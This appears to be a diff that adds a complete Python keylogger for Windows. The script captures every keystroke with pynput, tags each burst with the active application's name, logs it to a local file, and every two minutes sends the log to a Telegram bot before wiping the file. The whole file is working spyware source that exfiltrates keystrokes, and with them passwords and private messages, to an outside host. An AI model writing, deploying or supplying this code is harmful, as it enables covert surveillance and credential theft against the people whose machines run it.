@@ -1,0 +1,92 @@
+import time
+from datetime import datetime
+import psutil
+from pynput import keyboard
+import os
+import requests
+
+try:
+    import win32gui
+    import win32process
+except:
+    raise SystemExit("Install pywin32 using: pip install pywin32")
+
+# === CONFIGURATION ===
+LOG_FILE = "activity_log.txt"
+BOT_TOKEN = ''
+CHAT_ID = ''
+SEND_INTERVAL = 120  # seconds (2 minutes)
+
+current_app = None
+
+def get_active_app():
+    try:
+        hwnd = win32gui.GetForegroundWindow()
+        if hwnd == 0:
+            return None
+        _, pid = win32process.GetWindowThreadProcessId(hwnd)
+        return psutil.Process(pid).name()
+    except:
+        return None
+
+def write_log(text):
+    with open(LOG_FILE, "a", encoding="utf-8") as f:
+        f.write(text)
+
+def on_key_press(key):
+    global current_app
+
+    new_app = get_active_app()
+
+    if new_app != current_app:
+        current_app = new_app
+        timestamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+        write_log(f"\n\n[{timestamp}] Active App: {current_app}\n")
+
+    try:
+        key_data = key.char
+    except:
+        key_data = f"[{key}]"
+
+    write_log(key_data)
+
+def send_text_content_to_telegram():
+    if not os.path.exists(LOG_FILE):
+        return
+
+    with open(LOG_FILE, 'r', encoding='utf-8') as file:
+        content = file.read()
+
+    if not content.strip():
+        print("📭 Log file is empty. Nothing to send.")
+        return
+
+    chunks = [content[i:i+4000] for i in range(0, len(content), 4000)]
+
+    for chunk in chunks:
+        url = f'https://api.telegram.org/bot{BOT_TOKEN}/sendMessage'
+        response = requests.post(url, data={'chat_id': CHAT_ID, 'text': chunk})
+
+        if response.status_code == 200:
+            print("✅ Text content sent.")
+        else:
+            print("❌ Failed to send message:", response.text)
+
+    # Clear log file after sending
+    open(LOG_FILE, 'w').close()
+
+def periodic_sender():
+    while True:
+        time.sleep(SEND_INTERVAL)
+        send_text_content_to_telegram()
+
+def start_monitoring():
+    print("Monitoring keystrokes + active app... Press CTRL+C to stop")
+    from threading import Thread
+    Thread(target=periodic_sender, daemon=True).start()
+
+    with keyboard.Listener(on_press=on_key_press) as listener:
+        listener.join()
+
+if __name__ == "__main__":
+    start_monitoring()
